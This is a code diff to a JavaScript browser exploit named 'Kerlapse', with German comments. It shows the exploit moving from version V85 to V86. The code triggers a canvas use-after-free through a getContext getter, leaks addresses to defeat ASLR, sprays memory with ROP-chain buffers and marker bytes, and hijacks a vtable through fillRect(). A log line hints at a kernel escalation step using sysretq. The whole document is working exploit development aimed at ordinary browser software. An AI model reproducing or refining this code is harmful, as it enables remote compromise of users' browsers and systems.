@@ -1,5 +1,5 @@
 window.runKerlapseV68 = async function() {
-    KerUtils.log("Main", "=== STARTING KERLAPSE V85 ===", "info");
+    KerUtils.log("Main", "=== STARTING KERLAPSE V86 (MICRO-SPRAY) ===", "info");
 
     try {
         KerUtils.log("Stage 1", "Triggering Canvas UAF...", "info");
@@ -14,7 +14,7 @@ window.runKerlapseV68 = async function() {
             canvas.getContext('bitmaprenderer', {
                 get alpha() {
                     staleWrapper = canvas.getContext('2d');
-                    staleWrapper.lineWidth = 11.110011;
+                    staleWrapper.lineWidth = 1.2345e-300; // Marker setzen
                     return false;
                 }
             });
@@ -24,25 +24,31 @@ window.runKerlapseV68 = async function() {
         await new Promise(r => setTimeout(r, 150));
         KerUtils.log("Stage 2", "UAF Triggered. Overlap set.", "success");
 
-        // Stage 3: Addrof (brauchen wir immer noch für ASLR, falls die ROP-Chain eine Adresse braucht)
+        // Stage 3: Addrof Leak (Versucht den Marker zu lesen)
         let structAddress = await KerAddrof.leakAddress(staleWrapper);
-        if (structAddress === '0x0') KerUtils.log("Stage 3", "WARNING: Leak failed.", "error");
 
-        // Stage 4: ROP Chain aufbauen
+        // Stage 4: ROP Chain & Micro-Spray
         let ropChain = KerRop.buildChain();
         
-        KerUtils.log("Stage 4", `Spraying ${KerOffsets.SPRAY_COUNT} arrays...`, "info");
+        KerUtils.log("Stage 4", `Spraying ${KerOffsets.SPRAY_COUNT} micro-buffers (${KerOffsets.ARRAY_BYTES} bytes)...`, "info");
         let spray = [];
         for (let i = 0; i < KerOffsets.SPRAY_COUNT; i++) {
-            let arr = new BigUint64Array(KerOffsets.ARRAY_ELEMENTS);
+            // Uint8Array(768) statt BigUint64Array(96)
+            let arr = new Uint8Array(KerOffsets.ARRAY_BYTES);
+            
+            // ROP Chain am Anfang platzieren
             arr.set(ropChain, 0); 
+            
+            // Marker am Ende platzieren, um Overlap zu erkennen
+            KerRop.applyMarker(arr.buffer); 
+            
             spray.push(arr);
         }
 
         KerUtils.log("Stage 6", "Triggering VTable Hijack via fillRect()...", "warn");
         staleWrapper.fillRect(0, 0, 10, 10);
         
-        KerUtils.log("Stage 6", "SURVIVED: VTable Hijack failed.", "error");
+        KerUtils.log("Stage 6", "SURVIVED: VTable Hijack failed. (Or it worked, but sysretq failed).", "error");
 
     } catch(e) {
         KerUtils.log("FATAL", e.message, "error");
